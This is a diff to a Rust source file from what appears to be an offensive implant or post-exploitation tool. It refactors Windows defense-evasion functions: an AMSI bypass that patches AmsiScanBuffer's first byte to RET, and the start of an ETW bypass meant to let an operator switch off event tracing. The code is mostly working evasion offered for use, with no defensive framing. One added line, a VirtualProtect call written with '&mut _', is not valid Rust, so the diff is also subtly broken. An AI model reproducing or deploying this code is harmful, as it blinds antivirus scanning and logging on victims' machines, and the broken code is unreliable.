@@ -6,7 +6,7 @@
 /// the write and restored afterwards.
 #[cfg(windows)]
 pub fn amsi_bypass() -> Result<String, String> {
-    use crate::migrate::kernel32::{LoadLibraryA, GetProcAddress, VirtualProtect};
+    use crate::migrate::kernel32::*;
     let amsi = unsafe { LoadLibraryA(b"amsi.dll\0".as_ptr() as *const u8) };
     if amsi.is_null() {
         return Ok("wipe.evasion.amsi: amsi.dll is not loaded; nothing to blunt".to_string());
@@ -21,15 +21,14 @@ pub fn amsi_bypass() -> Result<String, String> {
     }
     unsafe { core::ptr::write_volatile(scan as *mut u8, 0xC3); }
     let _dummy = 0u32;
-    let mut old2 = old;
-    let _dummy2 = unsafe { VirtualProtect(scan as *mut c_void, 1, old, &mut old2) };
+    let _ = unsafe { VirtualProtect(scan as *mut c_void, 1, old, &mut _) };
     Ok("wipe.evasion.amsi: AmsiScanBuffer blunted (first byte RET)".to_string())
 }
 
 /// ETW: locate the trace-control interface so the operator can switch it off.
 #[cfg(windows)]
 pub fn etw_bypass() -> Result<String, String> {
-    use crate::migrate::kernel32::{LoadLibraryA, GetProcAddress, VirtualProtect};
+    use crate::migrate::kernel32::*;
     let ntdll = unsafe { LoadLibraryA(b"ntdll.dll\0".as_ptr() as *const u8) };
     if ntdll.is_null() {
         return Ok("wipe.evasion.etw: ntdll is not loaded".to_string());
